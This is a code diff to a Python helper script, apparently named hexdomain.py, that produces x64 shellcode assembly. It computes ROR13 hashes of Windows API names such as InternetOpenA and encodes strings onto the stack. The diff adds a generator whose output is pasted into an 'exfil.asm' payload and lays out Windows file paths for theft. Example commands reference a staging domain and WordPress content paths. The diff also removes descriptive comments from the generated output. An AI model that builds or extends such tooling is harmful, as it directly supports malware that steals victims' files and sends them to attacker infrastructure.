@@ -1,4 +1,5 @@
 import argparse
+import ntpath
 import sys
 
 def ror13_hash(name: str) -> int:
@@ -20,34 +21,30 @@ def string_to_hex_chunks(s: str, chunk_size: int = 8) -> list[tuple[str, int]]:
         for j, byte in enumerate(chunk):
             hex_val |= byte << (j * 8)
 
-        chunks.append((f"0x{hex_val:0{chunk_size*2}x}", len(s_bytes[i:i+chunk_size])))
+        if hex_val <= 0xFFFF:
+            fmt = "04x"
+        elif hex_val <= 0xFFFFFFFF:
+            fmt = "08x"
+        else:
+            fmt = "016x"
+        chunks.append((f"0x{hex_val:{fmt}}", len(s_bytes[i:i+chunk_size])))
 
     return chunks
 
 def generate_asm(label: str, s: str, base_offset: int = 128):
     chunks = string_to_hex_chunks(s)
 
-    print(f"; String: \"{s}\" ({len(s)+1} bytes with null)")
     print(f"{label}:")
 
     offset = base_offset
     for i, (hex_val, byte_count) in enumerate(chunks):
-        if i == 0:
-            print(f"    mov rax, {hex_val}")
+        val = int(hex_val, 16)
+        if val == 0:
+            print(f"    xor eax, eax")
             print(f"    mov [rbp - {offset}], rax")
         else:
-            # Determine optimal instruction size
-            val = int(hex_val, 16)
-            if val <= 0xFFFFFFFF:
-                if val <= 0xFFFF:
-                    print(f"    mov ax, {hex_val}")
-                    print(f"    mov word ptr [rbp - {offset}], ax")
-                else:
-                    print(f"    mov eax, {hex_val}")
-                    print(f"    mov dword ptr [rbp - {offset}], eax")
-            else:
-                print(f"    mov rax, {hex_val}")
-                print(f"    mov [rbp - {offset}], rax")
+            print(f"    mov rax, {hex_val}")
+            print(f"    mov [rbp - {offset}], rax")
 
         offset -= 8
 
@@ -63,19 +60,14 @@ def generate_copy_paste_asm(
 ):
     chunks = string_to_hex_chunks(s)
 
-    print(f"; Copy/paste snippet for {label}")
     print(f"{label}:")
 
     offset = base_offset
     for hex_val, _ in chunks:
         val = int(hex_val, 16)
-        if val <= 0xFFFFFFFF:
-            if val <= 0xFFFF:
-                print(f"    mov ax, {hex_val}")
-                print(f"    mov word ptr [rbp - {offset}], ax")
-            else:
-                print(f"    mov eax, {hex_val}")
-                print(f"    mov dword ptr [rbp - {offset}], eax")
+        if val == 0:
+            print(f"    xor eax, eax")
+            print(f"    mov [rbp - {offset}], rax")
         else:
             print(f"    mov rax, {hex_val}")
             print(f"    mov [rbp - {offset}], rax")
@@ -83,6 +75,21 @@ def generate_copy_paste_asm(
 
     print(f"    lea {lea_register}, [rbp - {base_offset}]")
     print()
+
+def generate_many_copy_paste_asm(
+    strings: list[str],
+    label_prefix: str,
+    base_offset: int,
+    offset_step: int,
+    lea_register: str,
+):
+    for idx, value in enumerate(strings):
+        generate_copy_paste_asm(
+            f"{label_prefix}_{idx}",
+            value,
+            base_offset=base_offset + (idx * offset_step),
+            lea_register=lea_register,
+        )
 
 def print_raw_hex(s: str):
     chunks = string_to_hex_chunks(s)
@@ -105,10 +112,127 @@ def print_raw_hex(s: str):
     return chunks
 
 def print_api_hashes(names: list[str]):
-    print("; ROR13 API hashes for shellcode")
     for name in names:
         h = ror13_hash(name)
-        print(f"    mov r8d, 0x{h:08x}    ; {name}")
+        print(f"    mov r8d, 0x{h:08x}")
+
+
+def _basename_start_index(full_path: str, base_name: str) -> int:
+    """Byte index of basename in full_path (ASCII)."""
+    if not base_name:
+        return 0
+    n = len(full_path)
+    m = len(base_name)
+    if n >= m and full_path[-m:] == base_name:
+        return n - m
+    idx = full_path.rfind(base_name)
+    if idx >= 0:
+        return idx
+    fl = full_path.lower()
+    bl = base_name.lower()
+    if n >= m and fl[-m:] == bl:
+        return n - m
+    idx = fl.rfind(bl)
+    if idx >= 0:
+        return idx
+    raise ValueError(
+        f"basename {base_name!r} not found as suffix in path {full_path!r}"
+    )
+
+
+def generate_exfil_files_bundle(
+    paths: list[str],
+    bases: list[int],
+    setup_labels: tuple[str, ...] = ("setup_jobs", "setup_logs", "setup_errors"),
+):
+    """
+    Emit mov blocks + setup_* lea/mov lines for load/asm/exfil.asm path layout.
+
+    bases[i] is the rbp displacement of the first byte of path i (same as
+    hexdomain --offset for a single string).
+    """
+    if len(paths) != len(bases):
+        raise ValueError("paths and bases must have the same length")
+    if len(paths) != len(setup_labels):
+        raise ValueError(
+            f"need {len(setup_labels)} paths for default exfil labels, got {len(paths)}"
+        )
+
+    print(
+        "; --- Paste into exfil.asm: replace embedded path mov blocks + setup_* lea/mov ---"
+    )
+    print(
+        "; path order: [0]=setup_jobs, [1]=setup_logs, [2]=setup_errors "
+        "(match setup_current_target indices)"
+    )
+    print()
+
+    setup_snippets: list[str] = []
+
+    for idx, (path, base_off) in enumerate(zip(paths, bases)):
+        label = setup_labels[idx]
+        base_name = ntpath.basename(path.replace("/", "\\"))
+        if not all(32 <= ord(c) < 127 for c in path):
+            raise ValueError(f"path must be ASCII: {path!r}")
+        if not all(32 <= ord(c) < 127 for c in base_name):
+            raise ValueError(f"basename must be ASCII: {base_name!r}")
+
+        bi = _basename_start_index(path, base_name)
+        basename_disp = base_off - bi
+        basename_len = len(base_name.encode("ascii"))
+
+        chunks = string_to_hex_chunks(path)
+        byte_len = len(path.encode("ascii")) + 1
+        last_byte_disp = base_off - (byte_len - 1)
+
+        print(f"; path {idx}: {path!r}")
+        print(f";   base rbp displacement (first byte): {base_off}")
+        print(
+            f";   bytes: {byte_len} (incl. NUL); last byte at [rbp - {last_byte_disp}]"
+        )
+        print(
+            f";   basename {base_name!r} -> lea [rbp - {basename_disp}], len {basename_len}"
+        )
+        if idx + 1 < len(bases):
+            next_base = bases[idx + 1]
+            if last_byte_disp <= next_base <= base_off:
+                print(
+                    f";   WARNING: next path base {next_base} falls inside "
+                    f"[{last_byte_disp}, {base_off}] — overlaps previous path; "
+                    f"raise next --path-bases entry or shorten path"
+                )
+
+        offset = base_off
+        for hex_val, _ in chunks:
+            val = int(hex_val, 16)
+            if val == 0:
+                print(f"    xor eax, eax")
+                print(f"    mov [rbp - {offset}], rax")
+            else:
+                print(f"    mov rax, {hex_val}")
+                print(f"    mov [rbp - {offset}], rax")
+            offset -= 8
+        print()
+
+        setup_snippets.append(
+            "\n".join(
+                [
+                    f"{label}:",
+                    f"    lea rax, [rbp - {base_off}]",
+                    f"    mov [rbp - 288], rax",
+                    f"    lea rax, [rbp - {basename_disp}]",
+                    f"    mov [rbp - 768], rax",
+                    f"    mov qword ptr [rbp - 776], {basename_len}",
+                    f"    jmp open_file",
+                ]
+            )
+        )
+
+    print("; --- setup blocks (only if offsets match your exfil.asm slots) ---")
+    print()
+    for snip in setup_snippets:
+        print(snip)
+        print()
 
 def build_parser():
     parser = argparse.ArgumentParser(
@@ -142,6 +266,45 @@ def build_parser():
         action="store_true",
         help="Also print a copy/paste-ready snippet using --offset/--reg",
     )
+    parser.add_argument(
+        "--targets",
+        nargs="+",
+        help="Generate snippets for multiple target strings in one call",
+    )
+    parser.add_argument(
+        "--prefix",
+        default="",
+        help="Optional prefix applied to each value passed via --targets",
+    )
+    parser.add_argument(
+        "--offset-step",
+        type=int,
+        default=32,
+        help="Offset delta between generated --targets snippets (default: 32)",
+    )
+    parser.add_argument(
+        "--label-prefix",
+        default="set_string",
+        help="Label prefix used for --targets snippets (default: set_string)",
+    )
+    parser.add_argument(
+        "--files",
+        nargs="+",
+        metavar="PATH",
+        help=(
+            "Windows file paths for load/asm/exfil.asm: emit mov [rbp-…] blocks, "
+            "basename lea/len math, and setup_* snippets. Pair with --path-bases."
+        ),
+    )
+    parser.add_argument(
+        "--path-bases",
+        default="256,544,608",
+        metavar="N,N,N",
+        help=(
+            "Comma-separated rbp displacements for the first byte of each --files "
+            "path (default: 256,544,608 for Jobs/Logs/Errors slots in exfil.asm)"
+        ),
+    )
     return parser
 
 
@@ -153,14 +316,55 @@ def main():
         print_api_hashes(args.hash_names)
         return
 
+    if args.files:
+        try:
+            bases = [int(x.strip()) for x in args.path_bases.split(",") if x.strip()]
+        except ValueError as e:
+            parser.error(f"--path-bases: invalid integers: {e}")
+        if len(bases) != len(args.files):
+            parser.error(
+                f"--files ({len(args.files)} paths) and --path-bases ({len(bases)} values) must match"
+            )
+        if len(args.files) == 3:
+            labels = ("setup_jobs", "setup_logs", "setup_errors")
+        else:
+            labels = tuple(f"setup_path_{i}" for i in range(len(args.files)))
+        try:
+            generate_exfil_files_bundle(args.files, bases, setup_labels=labels)
+        except ValueError as e:
+            parser.error(str(e))
+        return
+
+    if args.targets:
+        values = [f"{args.prefix}{target}" for target in args.targets]
+        if not args.snippet:
+            for idx, value in enumerate(values):
+                print_raw_hex(value)
+                print()
+                generate_asm(f"{args.label_prefix}_{idx}", value, base_offset=128)
+        else:
+            generate_many_copy_paste_asm(
+                values,
+                label_prefix=args.label_prefix,
+                base_offset=args.offset,
+                offset_step=args.offset_step,
+                lea_register=args.reg,
+            )
+        return
+
     if not args.target:
         parser.print_help()
         print()
         print("Examples:")
         print("  python hexdomain.py docs-share.org")
         print("  python hexdomain.py /share/wp-content/data/base --snippet --offset 1024 --reg r8")
+        print("  python hexdomain.py --prefix /share/wp-content/data/ --targets base cache sync edge --snippet --offset 1024 --offset-step 32 --reg rax")
         print("  python hexdomain.py --hash LoadLibraryA")
         print("  python hexdomain.py --hash InternetOpenA InternetConnectA")
+        print(
+            '  python hexdomain.py --files "C:\\\\ProgramData\\\\Events\\\\Jobs.evt" '
+            '"C:\\\\ProgramData\\\\Events\\\\Errors.evt" "C:\\\\ProgramData\\\\Events\\\\Logs.evt"'
+        )
         return
 
     target = args.target
